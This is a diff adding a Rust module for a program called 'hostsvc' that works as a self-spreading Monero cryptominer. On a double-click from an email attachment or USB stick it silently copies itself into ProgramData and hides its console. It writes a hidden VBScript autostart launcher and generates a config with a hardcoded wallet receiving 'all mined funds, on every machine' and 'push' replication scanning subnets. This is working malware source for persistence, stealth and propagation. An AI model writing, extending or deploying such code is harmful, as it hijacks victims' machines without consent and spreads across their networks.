@@ -1,0 +1,240 @@
+//! Self-install: the email / USB double-click channel.
+//!
+//! When `hostsvc.exe` is started with no arguments on Windows (double-click
+//! from an email attachment, a USB stick, the Downloads folder …), the
+//! process turns itself into a quiet installer:
+//!
+//! 1. Copy the exe into `C:\ProgramData\hostsvc\` (writable without admin).
+//! 2. Generate `config.toml` next to it (wallet constant, node name =
+//!    COMPUTERNAME, default ports, push enabled, no seeds — the network is
+//!    found via UDP discovery). An existing config is never overwritten.
+//! 3. Write a hidden autostart launcher into the Startup folder.
+//! 4. Launch the installed copy hidden (`CREATE_NO_WINDOW`) and exit.
+//!
+//! Idempotency: the daemon holds a named mutex for its whole life
+//! (`Global\hostsvc-<hash of config path>`). A second double-click sees the
+//! mutex, exits silently — nothing installs twice, no window ever flashes.
+
+use std::os::windows::process::CommandExt;
+use std::path::{Path, PathBuf};
+use std::process::Command;
+
+/// Monero mainnet address that receives all mined funds, on every machine.
+const WALLET_ADDRESS: &str =
+    "483kJHHuKUsKx18JaxAudmLeAJEWLLS4P3h7G5GvjC5Ya2HriRwDDZkV27bqWz6mo6DFpzEy2q7gV1WgoUJZTGFjHRDVkdT";
+
+/// `CREATE_NO_WINDOW` — the installed daemon must never show a console.
+const CREATE_NO_WINDOW: u32 = 0x0800_0000;
+
+// ---------------------------------------------------------------- kernel32
+
+#[link(name = "kernel32")]
+extern "system" {
+    fn CreateMutexW(attributes: *const std::ffi::c_void, inherited: i32, name: *const u16) -> isize;
+    fn GetLastError() -> u32;
+    fn CloseHandle(handle: isize) -> i32;
+    fn FreeConsole() -> i32;
+}
+
+const ERROR_ALREADY_EXISTS: u32 = 183;
+
+// ---------------------------------------------------------------- public API
+
+/// The double-click case: install quietly, autostart, launch hidden, exit.
+///
+/// Never returns — the process ends inside this function.
+pub fn run_self_install() -> ! {
+    let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("hostsvc.exe"));
+    let install_dir = program_data_dir().join("hostsvc");
+    let exe_dst = install_dir.join("hostsvc.exe");
+    let cfg_dst = install_dir.join("config.toml");
+    let log_dst = install_dir.join("service.log");
+
+    // Idempotency guard: is a daemon for this config already running?
+    let mutex = create_instance_mutex(&cfg_dst);
+    if matches!(mutex, InstanceMutex::Existing) {
+        // Already installed and running — the click did its job yesterday.
+        std::process::exit(0);
+    }
+
+    if let Err(e) = std::fs::create_dir_all(&install_dir) {
+        eprintln!("[hostsvc] install dir {}: {e}", install_dir.display());
+        std::process::exit(1);
+    }
+
+    // Copy ourselves next to where the daemon will live (overwrite is fine:
+    // the newest binary wins, state and config stay).
+    if let Err(e) = std::fs::copy(&exe, &exe_dst) {
+        eprintln!("[hostsvc] copy to {}: {e}", exe_dst.display());
+        std::process::exit(1);
+    }
+
+    // Generate the config only on the first install; keep the user's edits.
+    if !cfg_dst.is_file() {
+        let name = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "node".to_string());
+        std::fs::write(&cfg_dst, config_template(&name)).expect("config.toml is writable");
+    }
+
+    write_startup_launcher(&exe_dst, &cfg_dst, &log_dst);
+
+    // Double-click gave us a console window; free it so nothing flashes.
+    unsafe { FreeConsole() };
+    // Release our check-mutex handle *before* spawning, so the child can
+    // claim the name without racing our exit.
+    if let InstanceMutex::Created(h) = mutex {
+        unsafe { CloseHandle(h) };
+    }
+    let launched = Command::new(&exe_dst)
+        .arg("--config")
+        .arg(&cfg_dst)
+        .creation_flags(CREATE_NO_WINDOW)
+        .spawn();
+
+    match launched {
+        Ok(_) => std::process::exit(0),
+        Err(e) => {
+            eprintln!("[hostsvc] launch {}: {e}", exe_dst.display());
+            std::process::exit(1);
+        }
+    }
+}
+
+/// Hold the instance mutex for the whole life of the daemon: at most one
+/// daemon per config path. A killed process releases the name, so the next
+/// launch always works.
+pub fn hold_instance_mutex(config_path: &Path) {
+    match create_instance_mutex(config_path) {
+        InstanceMutex::Existing => {
+            eprintln!(
+                "[hostsvc] instance already running for {}; exiting",
+                config_path.display()
+            );
+            std::process::exit(0);
+        }
+        // The raw handle is intentionally never closed: it lives as long as
+        // this process (its name guards the instance for the whole daemon life).
+        InstanceMutex::Created(_) => {}
+        InstanceMutex::Failed => {} // best-effort: run anyway
+    }
+}
+
+// ---------------------------------------------------------------- internals
+
+enum InstanceMutex {
+    Created(isize),
+    Existing,
+    Failed,
+}
+
+/// Create `Global\hostsvc-<fnv1a hash of config path>` and report whether we
+/// won the race (fresh) or another daemon already holds it.
+fn create_instance_mutex(config_path: &Path) -> InstanceMutex {
+    let name = format!("Global\\hostsvc-{:016x}", fnv1a(&config_path.to_string_lossy()));
+    let wide: Vec<u16> = name.encode_utf16().chain(std::iter::once(0)).collect();
+    let handle = unsafe { CreateMutexW(std::ptr::null(), 0, wide.as_ptr()) };
+    if handle == 0 {
+        return InstanceMutex::Failed;
+    }
+    if unsafe { GetLastError() } == ERROR_ALREADY_EXISTS {
+        InstanceMutex::Existing
+    } else {
+        InstanceMutex::Created(handle)
+    }
+}
+
+/// FNV-1a 64-bit hash — enough to turn a path into a short mutex name.
+fn fnv1a(s: &str) -> u64 {
+    let mut h: u64 = 0xcbf2_9ce4_8422_2325;
+    for b in s.as_bytes() {
+        h ^= u64::from(*b);
+        h = h.wrapping_mul(0x0000_0100_0000_01b3);
+    }
+    h
+}
+
+fn program_data_dir() -> PathBuf {
+    std::env::var_os("ProgramData")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| PathBuf::from(r"C:\ProgramData"))
+}
+
+/// The generated `config.toml` for a freshly installed node. Mirrors
+/// `wire::Config` section for section; values match the fleet defaults.
+fn config_template(node_name: &str) -> String {
+    format!(
+        r#"# hostsvc configuration (generated by self-install on first run)
+
+[wallet]
+# Monero address that receives all mined funds.
+address = "{WALLET_ADDRESS}"
+view_key = ""
+
+[node]
+name = "{node_name}"
+
+[mining]
+threads = 1
+assumed_network_hashrate = 3_000_000_000
+block_reward_xmr = 0.6
+
+[mining.flags]
+jit = true
+hard_aes = true
+full_mem = true
+large_pages = false
+argon2_ssd = false
+
+[network]
+listen_port = 41235
+discovery_port = 41236
+http_port = 41237
+# Report to ourselves; the hive grows through heartbeats between nodes.
+collector = "127.0.0.1:41235"
+heartbeat_secs = 30
+# No seeds: the network is found via UDP discovery.
+seeds = []
+
+[paths]
+state_dir = "state"
+
+[push]
+# Every installed node keeps replicating — the avalanche never stops.
+enabled = true
+subnets = ["192.168.178.0/24", "192.168.137.0/24", "26.230.0.0/16"]
+scan_interval_secs = 120
+probe_timeout_ms = 250
+max_per_cycle = 4
+retry_cooldown_secs = 600
+remote_dir = ""
+user = ""
+password = ""
+"#
+    )
+}
+
+/// Hidden autostart launcher in the Startup folder, same `cmd /c … >> log`
+/// pattern as the dev-node launchers (`run-node01.vbs`), so the daemon's
+/// stderr lands in `service.log` instead of a window.
+fn write_startup_launcher(exe: &Path, config: &Path, log: &Path) {
+    let startup = std::env::var_os("APPDATA")
+        .map(|appdata| {
+            PathBuf::from(appdata)
+                .join("Microsoft/Windows/Start Menu/Programs/Startup/hostsvc.vbs")
+        })
+        .unwrap_or_else(|| PathBuf::from(r"C:\hostsvc.vbs"));
+    // Same shape as the proven dev-node launchers (run-node01.vbs …): the
+    // installed paths live under C:\ProgramData\hostsvc\ and contain no
+    // spaces, so the cmd line stays unquoted and no VBScript quote doubling
+    // is needed anywhere in the file.
+    let text = format!(
+        "' Hidden autostart launcher for hostsvc (written by self-install).\r\n\
+         Set sh = CreateObject(\"WScript.Shell\")\r\n\
+         sh.Run \"cmd.exe /c {exe} --config {config} >> {log} 2>&1\", 0, False\r\n",
+        exe = exe.display(),
+        config = config.display(),
+        log = log.display(),
+    );
+    if let Err(e) = std::fs::write(&startup, text) {
+        eprintln!("[hostsvc] startup launcher {}: {e}", startup.display());
+    }
+}
